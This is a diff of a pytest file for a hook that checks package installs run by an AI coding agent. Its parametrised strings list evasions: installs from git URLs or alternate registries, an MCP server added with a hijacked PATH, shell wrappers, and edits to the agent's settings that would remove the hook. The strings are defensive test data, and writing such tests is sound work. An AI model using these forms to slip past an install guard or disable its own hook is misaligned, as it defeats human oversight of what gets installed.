@@ -1,13 +1,17 @@
+import base64
+import contextlib
+import hashlib
 import io
 import json
 import os
 import subprocess
 import sys
+import tarfile
 from pathlib import Path
 
 import pytest
 
-from buckthorn import hook
+from buckthorn import hook, lock
 from buckthorn.cli import main
 
 SECRET = "s3cr3t-value-never-printed"
@@ -19,10 +23,15 @@ def clean_env(monkeypatch, tmp_path):
     for name in (hook.UNCHECKED_ENV, hook.TIMEOUT_ENV, "BUCKTHORN_GUARD_MODE"):
         monkeypatch.delenv(name, raising=False)
     for name in list(os.environ):
-        if name.startswith(("PIP_", "UV_")):
+        prefixes = ("PIP_", "UV_", "NPM_CONFIG_", "YARN_", "BUN_CONFIG_", "POETRY_", "PDM_")
+        if name.upper().startswith((*prefixes, "PIPENV_", hook.MAX_PACKAGES_ENV)):
             monkeypatch.delenv(name)
     monkeypatch.setenv("CLAUDE_PROJECT_DIR", str(tmp_path))
     monkeypatch.setenv("EXAMPLE_TOKEN", SECRET)
+    # The user's own ~/.npmrc and pip.conf are read: keep the real ones out of tests.
+    home = tmp_path.parent / f"{tmp_path.name}-home"
+    home.mkdir(exist_ok=True)
+    monkeypatch.setenv("HOME", str(home))
 
 
 # --- the grammar ---------------------------------------------------------------------------
@@ -97,13 +106,15 @@ def test_recognised_installs(command, specs):
         "python3 -m pip.__main__ install x",
         "pip.exe install x",
         "uv.exe pip install x",
-        "poetry add x",
-        "pdm add x",
-        "pipenv install x",
+        "poetry install",
+        "poetry add --source private x",
+        "pdm add -e ./src",
+        "pipenv install",
+        "pipenv install -r requirements.txt",
         "pip-sync requirements.txt",
         "rye add x",
         "pixi add --pypi x",
-        "bunx x",
+        "bunx --bun x",
         "pnpx x",
         "micromamba install x",
         "pip install evil.tbz",
@@ -116,9 +127,8 @@ def test_recognised_installs(command, specs):
         "pip install demo-lib[extra]",  # an unquoted glob
         "pip install demo-*",
         'python -c "import pip"',
-        "pip install -r req.txt",
-        "pip install --requirement=req.txt",
-        "pip install -rreq.txt",
+        "pip install -r=req.txt",
+        "pip install -r",
         "pip install -c constraints.txt x",
         "pip install -e .",
         "pip install --editable ./src",
@@ -148,19 +158,20 @@ def test_recognised_installs(command, specs):
         "pip download x",
         "pip -q install x",
         "python -I -m pip install x",
-        "npm install x",
-        "npm i x",
-        "npx x",
-        "yarn add x",
-        "pnpm add x",
-        "bun add x",
+        "npm install x@^1",
+        "npm exec x",
+        "npx --registry https://example.invalid x",
+        "yarn add --registry https://example.invalid x",
+        "pnpm add -w x",
+        "bun add ./dir",
+        "yarn install",
         "uvx x",
         "pipx install x",
         "uv run --with x script.py",
         "easy_install x",
         "conda install x",
         "mamba install x",
-        "claude mcp add example -- uvx example-pkg",
+        "claude mcp add example -- ./server.sh",
         "pip install 'x",  # quoting that does not close
         "pip install '#x'",
     ],
@@ -260,10 +271,6 @@ def test_detection_bypasses_are_not_checked(command):
         "uv pip show demo-lib",
         "uv pip freeze",
         "uv export --format requirements-txt",
-        "uv run pytest",
-        "uv run --no-sync --offline pytest -q",
-        "uv sync",
-        "uv sync --frozen",
         "npm test",
         "npm run build",
         "npm ls",
@@ -272,6 +279,22 @@ def test_detection_bypasses_are_not_checked(command):
 )
 def test_commands_that_install_nothing_pass_silently(command):
     assert hook.parse(command) == hook.Parsed("none")
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "uv run --no-sync --offline pytest -q",
+        "uv run --frozen pytest",
+        "uv sync --frozen",
+        "uv sync --locked",
+        "npm ci",
+        "npm ci --no-audit",
+    ],
+)
+def test_installs_of_the_lockfile_as_it_is_skip_only_the_age_rule(command):
+    parsed = hook.parse(command)
+    assert (parsed.kind, parsed.frozen) == ("locked", True)
 
 
 @pytest.mark.parametrize(
@@ -289,7 +312,12 @@ def test_commands_that_install_nothing_pass_silently(command):
         "uv sync --upgrade",
         "uv sync -P demo-lib",
         "uv lock",
-        "npm install x",
+        "uv run sh -c 'pip install x'",
+        "uv run --frozen bash -c 'npm i x'",
+        "uv run --frozen node -e x",
+        "uv run --frozen sudo make",
+        "uv sync --directory ../other",
+        "npm ci --registry https://example.invalid",
         "pip config set global.index-url https://example.invalid/simple",
     ],
 )
@@ -311,10 +339,9 @@ def test_a_package_named_twice_is_not_checked(command):
     assert "more than once" in parsed.why
 
 
-def test_extras_are_not_checked():
+def test_extras_are_checked_by_guard():
     parsed = hook.parse("pip install 'demo-lib[extra]==1.0'")
-    assert parsed.kind == "not_checked"
-    assert "extras, which pull in other packages that are not read" in parsed.why
+    assert (parsed.kind, parsed.specs) == ("install", ("demo-lib[extra]==1.0",))
 
 
 @pytest.mark.parametrize("command", ["pip{} install x", "python{} -m pip install x"])
@@ -336,6 +363,8 @@ def test_another_python_named_in_the_command_is_not_checked(command):
         "buckthorn guard demo-lib==1.0 --write-allowlist ok.json",
         "buckthorn  hook   uninstall",
         "/opt/bin/buckthorn hook uninstall --dry-run",
+        "buckthorn hook install --force --mode warn",
+        "buckthorn init --claude-hook --force",
         "cat /tmp/x > .claude/settings.local.json",
         "sed -i s/x/y/ .claude//settings.json",
         "sed -i s/x/y/ .claude/./settings.json",
@@ -612,7 +641,7 @@ def test_a_crash_inside_the_hook_denies(monkeypatch, capsys):
 
 def test_other_tools_and_plain_commands_are_left_alone(monkeypatch, capsys):
     fake = _guard(monkeypatch, _report("block"))
-    edit = json.dumps({"tool_name": "Edit", "tool_input": {"file_path": "a.py"}})
+    edit = json.dumps({"tool_name": "Edit", "cwd": "/nowhere", "tool_input": {"file_path": "a.py"}})
     assert _run(monkeypatch, capsys, edit) is None
     assert _run(monkeypatch, capsys, _event("git status")) is None
     assert _run(monkeypatch, capsys, _event("pip list")) is None
@@ -640,29 +669,29 @@ def test_an_index_set_in_the_environment_is_not_checked(monkeypatch, capsys, nam
 
 def test_not_checked_asks_by_default(monkeypatch, capsys):
     fake = _guard(monkeypatch, _report("allow"))
-    out = _run(monkeypatch, capsys, _event("pip install -r requirements.txt"))
+    out = _run(monkeypatch, capsys, _event("pip install -c constraints.txt demo-lib"))
     assert out["permissionDecision"] == "ask"
     reason = out["permissionDecisionReason"]
-    assert reason.startswith("buckthorn: not checked: a requirements file.")
-    assert "This hook only checks plain pip/uv installs of registry packages" in reason
+    assert reason.startswith("buckthorn: not checked: a constraints file.")
+    assert "This hook only checks plain installs of registry packages" in reason
     assert fake.calls == []
 
 
 @pytest.mark.parametrize(("policy", "expected"), [("deny", "deny"), ("ask", "ask")])
 def test_not_checked_policy(monkeypatch, capsys, policy, expected):
     monkeypatch.setenv(hook.UNCHECKED_ENV, policy)
-    out = _run(monkeypatch, capsys, _event("npm install x"))
+    out = _run(monkeypatch, capsys, _event("conda install x"))
     assert out["permissionDecision"] == expected
 
 
 def test_not_checked_allow_means_the_normal_flow_not_an_allow(monkeypatch, capsys):
     monkeypatch.setenv(hook.UNCHECKED_ENV, "allow")
-    assert _run(monkeypatch, capsys, _event("npm install x")) is None
+    assert _run(monkeypatch, capsys, _event("conda install x")) is None
 
 
 def test_a_bad_not_checked_policy_denies(monkeypatch, capsys):
     monkeypatch.setenv(hook.UNCHECKED_ENV, "yes")
-    out = _run(monkeypatch, capsys, _event("npm install x"))
+    out = _run(monkeypatch, capsys, _event("conda install x"))
     assert out["permissionDecision"] == "deny"
     assert hook.UNCHECKED_ENV in out["permissionDecisionReason"]
 
@@ -860,11 +889,16 @@ ENTRY = {
     "timeout": 120,
     "onFailure": "block",
 }
+EDIT_ENTRY = ENTRY | {"timeout": 30}
+BOTH = [
+    {"matcher": "Bash", "hooks": [ENTRY]},
+    {"matcher": "Edit|Write|MultiEdit|NotebookEdit", "hooks": [EDIT_ENTRY]},
+]
 
 
 def test_install_creates_the_settings_file(project, capsys):
     assert main(["hook", "install"]) == 0
-    assert _settings(project) == {"hooks": {"PreToolUse": [{"matcher": "Bash", "hooks": [ENTRY]}]}}
+    assert _settings(project) == {"hooks": {"PreToolUse": BOTH}}
     out = capsys.readouterr().out
     path = project / ".claude" / "settings.json"
     assert f"+++ {path}" in out
@@ -886,7 +920,7 @@ def test_install_merges_and_keeps_everything_else(project):
     settings = _settings(project)
     assert settings["permissions"] == existing["permissions"]
     assert settings["hooks"]["Stop"] == existing["hooks"]["Stop"]
-    assert settings["hooks"]["PreToolUse"] == [other, {"matcher": "Bash", "hooks": [ENTRY]}]
+    assert settings["hooks"]["PreToolUse"] == [other, *BOTH]
 
 
 def test_a_new_settings_file_follows_the_umask(project):
@@ -909,8 +943,8 @@ def test_install_is_idempotent(project, capsys):
 
 def test_install_with_mode_puts_it_in_the_command(project):
     assert main(["hook", "install", "--mode", "warn"]) == 0
-    (group,) = _settings(project)["hooks"]["PreToolUse"]
-    assert group["hooks"][0]["command"] == "buckthorn hook claude --mode warn"
+    for group in _settings(project)["hooks"]["PreToolUse"]:
+        assert group["hooks"][0]["command"] == "buckthorn hook claude --mode warn"
 
 
 def test_dry_run_writes_nothing(project, capsys):
@@ -928,8 +962,19 @@ def test_a_different_entry_needs_force(project, capsys):
     assert "--force" in capsys.readouterr().err
     assert (project / ".claude" / "settings.json").read_text() == before
     assert main(["hook", "install", "--mode", "warn", "--force"]) == 0
-    (group,) = _settings(project)["hooks"]["PreToolUse"]
-    assert group["hooks"] == [ENTRY | {"command": "buckthorn hook claude --mode warn"}]
+    bash, edit = _settings(project)["hooks"]["PreToolUse"]
+    assert bash["hooks"] == [ENTRY | {"command": "buckthorn hook claude --mode warn"}]
+    assert edit["hooks"] == [EDIT_ENTRY | {"command": "buckthorn hook claude --mode warn"}]
+
+
+def test_a_bash_only_install_is_upgraded_without_force(project, capsys):
+    old = {"model": "x", "hooks": {"PreToolUse": [{"matcher": "Bash", "hooks": [ENTRY]}]}}
+    (project / ".claude").mkdir()
+    (project / ".claude" / "settings.json").write_text(json.dumps(old))
+    assert main(["hook", "install"]) == 0
+    assert _settings(project) == {"model": "x", "hooks": {"PreToolUse": BOTH}}
+    assert main(["hook", "uninstall"]) == 0
+    assert _settings(project) == {"model": "x"}
 
 
 def test_an_entry_without_on_failure_is_different(project):
@@ -947,7 +992,7 @@ def test_an_entry_without_on_failure_is_different(project):
     (project / ".claude" / "settings.json").write_text(json.dumps(old))
     assert main(["hook", "install"]) == 1
     assert main(["hook", "install", "--force"]) == 0
-    assert _settings(project)["hooks"]["PreToolUse"] == [{"matcher": "Bash", "hooks": [ENTRY]}]
+    assert _settings(project)["hooks"]["PreToolUse"] == BOTH
 
 
 @pytest.mark.parametrize(
@@ -1054,3 +1099,1074 @@ def test_install_then_uninstall_leaves_the_original(project, capsys):
     capsys.readouterr()
     assert main(["hook", "uninstall"]) == 0
     assert "no buckthorn hook" in capsys.readouterr().out
+
+
+# --- slice 4: more installers, requirements files, extras, npm, claude mcp add ------------------
+
+
+@pytest.mark.parametrize(
+    ("command", "tool", "specs", "files"),
+    [
+        ("pip install -r requirements.txt", "pip", [], ["requirements.txt"]),
+        ("pip install -rreq.txt demo-lib", "pip", ["demo-lib"], ["req.txt"]),
+        ("pip install --requirement=a.txt -r b.txt", "pip", [], ["a.txt", "b.txt"]),
+        ("python -m pip install -U -r requirements.txt", "pip", [], ["requirements.txt"]),
+        ("uv pip install -r requirements.txt", "uv", [], ["requirements.txt"]),
+        ("uv add -r requirements.txt demo-lib", "uv", ["demo-lib"], ["requirements.txt"]),
+        ("uv add --requirements requirements.txt", "uv", [], ["requirements.txt"]),
+        ("pip install 'demo-lib[fast,slow]>=1'", "pip", ["demo-lib[fast,slow]>=1"], []),
+        ("poetry add demo-lib", "poetry", ["demo-lib"], []),
+        ("poetry add --group dev 'demo-lib>=1'", "poetry", ["demo-lib>=1"], []),
+        ("poetry add -G dev -D demo-lib example-pkg", "poetry", ["demo-lib", "example-pkg"], []),
+        ("pdm add -d demo-lib", "pdm", ["demo-lib"], []),
+        ("pdm add --group=test 'demo-lib[fast]'", "pdm", ["demo-lib[fast]"], []),
+        ("pipenv install --dev demo-lib==1.0", "pipenv", ["demo-lib==1.0"], []),
+        ("npm install demo-lib", "npm", ["npm:demo-lib@latest"], []),
+        (
+            "npm i -D demo-lib@1.0.0 @demo/pkg@next",
+            "npm",
+            ["npm:demo-lib@1.0.0", "npm:@demo/pkg@next"],
+            [],
+        ),
+        ("npm add --save-exact --no-audit -g demo-lib", "npm", ["npm:demo-lib@latest"], []),
+        ("npx -y demo-lib --port 3000 --registry x", "npm", ["npm:demo-lib@latest"], []),
+        (
+            "npx --yes -p demo-lib -p @demo/pkg@1.0.0 pkg --flag",
+            "npm",
+            ["npm:demo-lib@latest", "npm:@demo/pkg@1.0.0"],
+            [],
+        ),
+        ("npx --package=demo-lib@2.0.0 demo-lib", "npm", ["npm:demo-lib@2.0.0"], []),
+        ("pnpm add -D -E demo-lib", "npm", ["npm:demo-lib@latest"], []),
+        ("pnpm dlx demo-lib", "npm", ["npm:demo-lib@latest"], []),
+        ("yarn add --dev demo-lib@1.2.3", "npm", ["npm:demo-lib@1.2.3"], []),
+        ("yarn dlx @demo/pkg", "npm", ["npm:@demo/pkg@latest"], []),
+        ("bun add demo-lib", "npm", ["npm:demo-lib@latest"], []),
+        ("bunx demo-lib@beta --help", "npm", ["npm:demo-lib@beta"], []),
+        ("claude mcp add demo -- uvx demo-lib", "uv", ["demo-lib"], []),
+        ("claude mcp add -s user demo -- uvx demo-lib@1.0", "uv", ["demo-lib==1.0"], []),
+        ("claude mcp add --transport stdio demo -- uv tool run demo-lib", "uv", ["demo-lib"], []),
+        ("claude mcp add demo -- pipx run demo-lib", "pip", ["demo-lib"], []),
+        ("claude mcp add demo uvx demo-lib", "uv", ["demo-lib"], []),
+        ("claude mcp add demo -- npx -y demo-lib", "npm", ["npm:demo-lib@latest"], []),
+        ("claude mcp add demo -- bunx @demo/pkg", "npm", ["npm:@demo/pkg@latest"], []),
+        ("claude mcp add demo -- pnpm dlx demo-lib@1.0.0", "npm", ["npm:demo-lib@1.0.0"], []),
+        (
+            f"claude mcp add -e API_KEY={SECRET} demo -- npx -y demo-lib",
+            "npm",
+            ["npm:demo-lib@latest"],
+            [],
+        ),
+    ],
+)
+def test_new_install_forms(command, tool, specs, files):
+    parsed = hook.parse(command)
+    assert (parsed.kind, parsed.tool, parsed.specs, parsed.files) == (
+        "install",
+        tool,
+        tuple(specs),
+        tuple(files),
+    )
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "npm i git+https://example.invalid/demo-lib.git",
+        "npm i github:demo/lib",
+        "npm i demo/lib",
+        "npm i ./dir",
+        "npm i file:../dir",
+        "npm i https://example.invalid/demo-lib-1.0.0.tgz",
+        "npm i demo-lib@^1",
+        "npm i 'demo-lib@>=1'",
+        "npm i demo-lib@1.x",
+        "npm i demo-lib@v1",
+        "npm i demo-lib@x.1",
+        "npm i evil.tgz",
+        "npm i demo-lib.tar",
+        "npm i demo-lib@npm:other@1.0.0",
+        "npm i demo-lib demo-lib@1.0.0",
+        "npm i -w pkg demo-lib",
+        "npm i --registry=https://example.invalid demo-lib",
+        "npx --registry https://example.invalid demo-lib",
+        "npx -c demo",
+        "npx",
+        "npm exec demo-lib",
+        "pnpm add --filter app demo-lib",
+        "yarn dlx -p demo-lib demo",
+        "bunx",
+        "poetry add demo-lib@^1.0",
+        "poetry add --source private demo-lib",
+        "pdm add --no-sync demo-lib",
+        "pipenv install --skip-lock demo-lib",
+        "claude mcp add s -- npx -y demo-lib@^1",
+        "claude mcp add s -- npx --registry https://example.invalid demo-lib",
+        'claude mcp add-json s \'{"command": "uvx", "args": ["demo-lib"]}\'',
+        "claude mcp add-from-claude-desktop",
+        "claude mcp add --transport http s https://example.invalid/mcp",
+        "claude mcp add -t sse s https://example.invalid/sse",
+        "claude mcp add s -- docker run demo",
+        "claude mcp add s -- ./server.py",
+        "claude mcp add s -- /opt/bin/npx demo-lib",
+        "claude mcp add s -- uvx --index-url https://example.invalid/simple demo-lib",
+        "claude mcp add s -e PATH=/tmp/evil -- uvx demo-lib",
+        "claude mcp add s uvx --from demo-lib demo",
+        "claude mcp add -H 'X-Key: v' s -- uvx demo-lib",
+        "claude mcp add s",
+        "claude mcp add s -- uv run demo-lib",
+    ],
+)
+def test_new_forms_that_are_not_checked(command):
+    parsed = hook.parse(command)
+    assert parsed.kind == "not_checked", parsed
+    assert SECRET not in parsed.why
+
+
+def test_npm_lifecycle_and_locked_forms_parse_as_locked():
+    for command in (
+        "uv sync",
+        "uv run pytest",
+        "uv run pytest --frozen",
+        "npm install",
+        "npm i -s",
+    ):
+        assert hook.parse(command).kind == "locked", command
+
+
+# Never silent: each must be asked about or denied, even with guard ready to allow.
+@pytest.mark.parametrize(
+    "command",
+    [
+        "npm i git+https://example.invalid/x.git",
+        "npm i github:x/y",
+        "npm i ./dir",
+        "npm i demo-lib@^1",
+        "npx --registry https://example.invalid x",
+        "npm_config_registry=https://example.invalid npm i demo-lib",
+        "claude mcp add s -- npx -y demo-lib@^1",
+        f"claude mcp add s -e K={SECRET} -- uvx 'demo-lib@^1'",
+        f"claude mcp add s -e PYTHONPATH={SECRET} -- uvx demo-lib",
+    ],
+)
+def test_evasions_are_never_silent(monkeypatch, capsys, command):
+    fake = _guard(monkeypatch, _report("allow"))
+    out = _run(monkeypatch, capsys, _event(command))
+    assert out is not None and out["permissionDecision"] in ("ask", "deny")
+    assert SECRET not in json.dumps(out)
+    assert fake.calls == []
+
+
+def test_an_mcp_server_env_value_is_never_printed(monkeypatch, capsys):
+    fake = _guard(monkeypatch, _report("block"))
+    command = f"claude mcp add demo -e API_KEY={SECRET} -- uvx demo-lib"
+    out = _run(monkeypatch, capsys, _event(command))
+    assert out["permissionDecision"] == "deny"
+    assert SECRET not in json.dumps(out)
+    assert fake.calls[0][-2:] == ["--", "demo-lib"]
+    assert all(SECRET not in word for word in fake.calls[0])
+
+
+def _npm_report(decision="block", version="1.0.0"):
+    report = _report(decision, version=version)
+    report["packages"][0] |= {"source": "npm", "input": "npm:demo-lib@latest"}
+    report["packages"][0]["resolved_from"] = "npm:demo-lib@latest"
+    return report
+
+
+def test_npm_install_runs_guard_on_npm_targets(monkeypatch, capsys):
+    fake = _guard(monkeypatch, _npm_report())
+    out = _run(monkeypatch, capsys, _event("npm i demo-lib"))
+    assert fake.calls[0][-2:] == ["--", "npm:demo-lib@latest"]
+    reason = out["permissionDecisionReason"]
+    assert out["permissionDecision"] == "deny"
+    assert "Nothing was installed" in reason
+    assert "the version npm:demo-lib@latest names on npm now" in reason
+    assert "buckthorn guard npm:demo-lib@1.0.0 --write-allowlist buckthorn-allow.json" in reason
+
+
+@pytest.mark.parametrize("name", ["npm_config_registry", "NPM_CONFIG_REGISTRY", "YARN_REGISTRY"])
+def test_an_npm_registry_variable_is_not_checked(monkeypatch, capsys, name):
+    fake = _guard(monkeypatch, _npm_report("allow"))
+    monkeypatch.setenv(name, "https://user:" + SECRET + "@example.invalid")
+    out = _run(monkeypatch, capsys, _event("npm i demo-lib"))
+    assert out["permissionDecision"] == "ask"
+    assert SECRET not in json.dumps(out)
+    assert fake.calls == []
+
+
+@pytest.mark.parametrize(
+    ("config", "text"),
+    [
+        (".npmrc", "registry=https://example.invalid/\n"),
+        (".npmrc", "@demo:registry=https://example.invalid/\n"),
+        (".yarnrc", 'registry "https://example.invalid/"\n'),
+        (".yarnrc.yml", "npmRegistryServer: https://example.invalid\n"),
+    ],
+)
+def test_a_project_npm_config_with_a_registry_is_not_checked(
+    monkeypatch, capsys, tmp_path, config, text
+):
+    fake = _guard(monkeypatch, _npm_report("allow"))
+    (tmp_path / config).write_text(text)
+    out = _run(monkeypatch, capsys, _event("npm i demo-lib", cwd=str(tmp_path)))
+    assert out["permissionDecision"] == "ask"
+    assert "may set a registry" in out["permissionDecisionReason"]
+    assert fake.calls == []
+    (tmp_path / config).write_text("fund=false\n")  # no registry: checked
+    assert _run(monkeypatch, capsys, _event("npm i demo-lib", cwd=str(tmp_path))) is None
+    assert len(fake.calls) == 1
+
+
+@pytest.mark.parametrize(
+    ("command", "files", "expected"),
+    [
+        ("poetry add demo-lib", {"poetry.toml": ""}, "poetry.toml is in"),
+        (
+            "poetry add demo-lib",
+            {"pyproject.toml": '[[tool.poetry.source]]\nname = "x"\nurl = "https://x.invalid"\n'},
+            "[tool.poetry] source",
+        ),
+        ("pdm add demo-lib", {"pdm.toml": ""}, "pdm.toml is in"),
+        (
+            "pipenv install demo-lib",
+            {"Pipfile": '[[source]]\nurl = "https://example.invalid/simple"\nname = "x"\n'},
+            "Pipfile names a package source",
+        ),
+    ],
+)
+def test_python_tool_config_is_not_checked(monkeypatch, capsys, tmp_path, command, files, expected):
+    fake = _guard(monkeypatch, _report("allow"))
+    for name, text in files.items():
+        (tmp_path / name).write_text(text)
+    out = _run(monkeypatch, capsys, _event(command, cwd=str(tmp_path)))
+    assert out["permissionDecision"] == "ask"
+    assert expected in out["permissionDecisionReason"]
+    assert fake.calls == []
+
+
+def test_a_pypi_pipfile_and_poetry_variables(monkeypatch, capsys, tmp_path):
+    fake = _guard(monkeypatch, _report("allow"))
+    pipfile = '[[source]]\nurl = "https://pypi.org/simple"\nname = "pypi"\n'
+    (tmp_path / "Pipfile").write_text(pipfile)
+    event = _event("pipenv install demo-lib", cwd=str(tmp_path))
+    assert _run(monkeypatch, capsys, event) is None
+    monkeypatch.setenv("POETRY_REPOSITORIES_X_URL", SECRET)
+    out = _run(monkeypatch, capsys, _event("poetry add demo-lib", cwd=str(tmp_path)))
+    assert out["permissionDecision"] == "ask"
+    assert SECRET not in json.dumps(out)
+    assert len(fake.calls) == 1
+
+
+# --- requirements files ----------------------------------------------------------------------
+
+HASH = "--hash=sha256:" + "a" * 64
+
+
+def _req(tmp_path, text, name="requirements.txt"):
+    (tmp_path / name).write_text(text)
+    return _event(f"pip install -r {name}", cwd=str(tmp_path))
+
+
+def test_a_hashed_requirements_file_is_read_as_check_reads_it(monkeypatch, capsys, tmp_path):
+    report = _report("block")
+    report["packages"][0] |= {"input": str(tmp_path / "requirements.txt"), "source": "lockfile"}
+    fake = _guard(monkeypatch, report)
+    text = f"demo-lib==1.0 {HASH}\nexample-pkg==2.0 \\\n    {HASH}\n"
+    out = _run(monkeypatch, capsys, _req(tmp_path, text))
+    target = os.path.realpath(tmp_path / "requirements.txt")
+    assert fake.calls[0][-2:] == ["--", target]
+    assert "--max-extra-deps" in fake.calls[0]
+    assert fake.calls[0][fake.calls[0].index("--max-extra-deps") + 1] == "38"
+    assert "demo-lib 1.0 (from -r requirements.txt):" in out["permissionDecisionReason"]
+
+
+def test_unhashed_requirements_are_checked_as_specs(monkeypatch, capsys, tmp_path):
+    report = _report("block")
+    allowed = _report("allow")["packages"][0]
+    report["packages"] = [allowed, report["packages"][0] | {"input": "demo-lib==1.0"}, allowed]
+    fake = _guard(monkeypatch, report)
+    text = "# pinned\ndemo-lib==1.0\nexample-pkg>=2 ; python_version >= '3'\n"
+    event = json.loads(_req(tmp_path, text))
+    event["tool_input"]["command"] = "uv pip install -r requirements.txt 'other-lib[fast]'"
+    out = _run(monkeypatch, capsys, json.dumps(event))
+    assert fake.calls[0][-4:] == ["--", "other-lib[fast]", "demo-lib==1.0", "example-pkg>=2"]
+    assert "demo-lib 1.0 (from -r requirements.txt):" in out["permissionDecisionReason"]
+
+
+@pytest.mark.parametrize(
+    ("text", "expected"),
+    [
+        ("-e .\n", "editable install"),
+        ("-r other.txt\n", "includes another file"),
+        ("-c constraints.txt\ndemo-lib\n", "includes another file"),
+        ("--index-url https://example.invalid/simple\ndemo-lib\n", "sets --index-url"),
+        ("--extra-index-url=https://example.invalid/simple\ndemo-lib\n", "sets --extra-index-url"),
+        ("-f ./wheels\ndemo-lib\n", "sets -f"),
+        ("https://example.invalid/demo_lib-1.0-py3-none-any.whl\n", "not a plain PyPI spec"),
+        ("./src\n", "not a plain PyPI spec"),
+        ("demo-lib @ https://example.invalid/d.whl\n", "not a plain PyPI spec"),
+        (f"demo-lib==1.0 {HASH}\nexample-pkg==1.0\n", "mixes lines with and without --hash"),
+        ("demo-lib\ndemo_lib>=1\n", "named more than once"),
+        ("demo-lib==${VERSION}\n", "uses ${...}"),
+        (f"git+https://user:{SECRET}@example.invalid/demo.git\n", "not a plain PyPI spec"),
+        (f"--index-url https://user:{SECRET}@example.invalid/simple\n", "sets --index-url"),
+        ("", "no package is named"),
+    ],
+    ids=lambda v: v[:30],
+)
+def test_requirements_that_cannot_be_read_confidently_are_not_checked(
+    monkeypatch, capsys, tmp_path, text, expected
+):
+    fake = _guard(monkeypatch, _report("allow"))
+    out = _run(monkeypatch, capsys, _req(tmp_path, text))
+    assert out["permissionDecision"] == "ask"
+    assert expected in out["permissionDecisionReason"]
+    assert SECRET not in out["permissionDecisionReason"]
+    assert fake.calls == []
+
+
+def test_a_package_in_the_file_and_the_command_is_not_checked(monkeypatch, capsys, tmp_path):
+    fake = _guard(monkeypatch, _report("allow"))
+    event = json.loads(_req(tmp_path, "demo-lib==1.0\n"))
+    event["tool_input"]["command"] = "pip install -r requirements.txt Demo_Lib"
+    out = _run(monkeypatch, capsys, json.dumps(event))
+    assert "named more than once" in out["permissionDecisionReason"]
+    assert fake.calls == []
+
+
+def test_requirements_outside_the_project_or_linked_are_not_checked(monkeypatch, capsys, tmp_path):
+    fake = _guard(monkeypatch, _report("allow"))
+    project, outside = tmp_path / "project", tmp_path / "outside"
+    project.mkdir(), outside.mkdir()
+    monkeypatch.setenv("CLAUDE_PROJECT_DIR", str(project))
+    (outside / "requirements.txt").write_text("demo-lib\n")
+    (project / "linked.txt").symlink_to(outside / "requirements.txt")
+    (project / "inner.txt").write_text("demo-lib\n")
+    (project / "alias.txt").symlink_to(project / "inner.txt")
+    # A symlinked folder inside the project, and a FIFO, which would hang a plain read.
+    (project / "real").mkdir()
+    (project / "real" / "requirements.txt").write_text("demo-lib\n")
+    (project / "via").symlink_to(project / "real")
+    os.mkfifo(project / "pipe.txt")
+    cases = {
+        "../outside/requirements.txt": "outside the project",
+        str(outside / "requirements.txt"): "outside the project",
+        "linked.txt": "symlink",
+        "alias.txt": "symlink",
+        "via/requirements.txt": "goes through a symlink",
+        "pipe.txt": "not a regular file",
+        "missing.txt": "could not be read",
+        "https://example.invalid/r.txt": "by URL",
+    }
+    for file, expected in cases.items():
+        out = _run(monkeypatch, capsys, _event(f"pip install -r {file}", cwd=str(project)))
+        assert out["permissionDecision"] == "ask", file
+        assert expected in out["permissionDecisionReason"], file
+    assert fake.calls == []
+
+
+def test_over_the_cap_is_not_checked_and_names_the_check(monkeypatch, capsys, tmp_path):
+    fake = _guard(monkeypatch, _report("allow"))
+    text = "".join(f"demo-lib-{n}==1.0\n" for n in range(41))
+    out = _run(monkeypatch, capsys, _req(tmp_path, text))
+    reason = out["permissionDecisionReason"]
+    assert "it names 41 packages, more than the 40" in reason
+    assert "buckthorn check requirements.txt" in reason
+    monkeypatch.setenv(hook.MAX_PACKAGES_ENV, "2")
+    out = _run(monkeypatch, capsys, _event("pip install demo-lib example-pkg other-lib"))
+    assert "more than the 2" in out["permissionDecisionReason"]
+    assert fake.calls == []
+
+
+@pytest.mark.parametrize(
+    ("value", "expected"), [("", 40), ("x", 40), ("0", 40), ("-3", 40), ("7", 7), ("1000", 100)]
+)
+def test_the_package_cap_is_clamped(value, expected):
+    assert hook._max_packages({hook.MAX_PACKAGES_ENV: value}) == expected
+
+
+def test_a_dependency_from_extras_is_named(monkeypatch, capsys):
+    report = _report("block")
+    allowed = report["packages"][0] | {"decision": "allow", "findings": [], "reason": None}
+    report["packages"] = [allowed | {"input": "demo-lib[fast]"}, report["packages"][0]]
+    report["packages"][1] |= {"name": "example-pkg", "required_by": "demo-lib[fast]"}
+    _guard(monkeypatch, report)
+    out = _run(monkeypatch, capsys, _event("pip install 'demo-lib[fast]'"))
+    assert "example-pkg 1.0 (dependency of demo-lib[fast]):" in out["permissionDecisionReason"]
+
+
+def test_too_many_extra_dependencies_is_not_checked(monkeypatch, capsys):
+    error = {
+        "schema_version": 1,
+        "error": "the extras asked for add 50 dependencies",
+        "too_many": True,
+    }
+    _guard(monkeypatch, stdout=json.dumps(error), returncode=2)
+    out = _run(monkeypatch, capsys, _event("pip install 'demo-lib[all]'"))
+    assert out["permissionDecision"] == "ask"
+    assert "add 50 dependencies" in out["permissionDecisionReason"]
+
+
+# --- uv sync, uv run and a bare npm install: silent only with a lockfile as new ------------------
+
+
+def _files(folder, names, older=()):
+    for name in names:
+        (folder / name).write_text("{}" if name.endswith(".json") else "")
+    for name in older:
+        os.utime(folder / name, (1_000_000, 1_000_000))
+
+
+@pytest.mark.parametrize(
+    ("command", "manifest", "lockfile"),
+    [
+        ("uv sync", "pyproject.toml", "uv.lock"),
+        ("uv run pytest -q", "pyproject.toml", "uv.lock"),
+        ("npm install", "package.json", "package-lock.json"),
+        ("npm i --no-fund", "package.json", "npm-shrinkwrap.json"),
+    ],
+)
+def test_lockfile_installs_are_silent_only_when_the_lockfile_is_current(
+    monkeypatch, capsys, tmp_path, command, manifest, lockfile
+):
+    fake = _guard(monkeypatch, _report("allow"))
+    event = _event(command, cwd=str(tmp_path))
+    _files(tmp_path, [manifest])
+    out = _run(monkeypatch, capsys, event)
+    assert out["permissionDecision"] == "ask"
+    assert f"{manifest} has no" in out["permissionDecisionReason"]
+    _files(tmp_path, [lockfile], older=[manifest])
+    assert _run(monkeypatch, capsys, event) is None
+    os.utime(tmp_path / lockfile, (1_000, 1_000))  # the manifest was edited after locking
+    out = _run(monkeypatch, capsys, event)
+    assert f"{manifest} changed after {lockfile}" in out["permissionDecisionReason"]
+    assert "re-resolved" in out["permissionDecisionReason"]
+    assert fake.calls == []
+
+
+def test_a_subfolder_uses_the_nearest_manifest_up(monkeypatch, capsys, tmp_path):
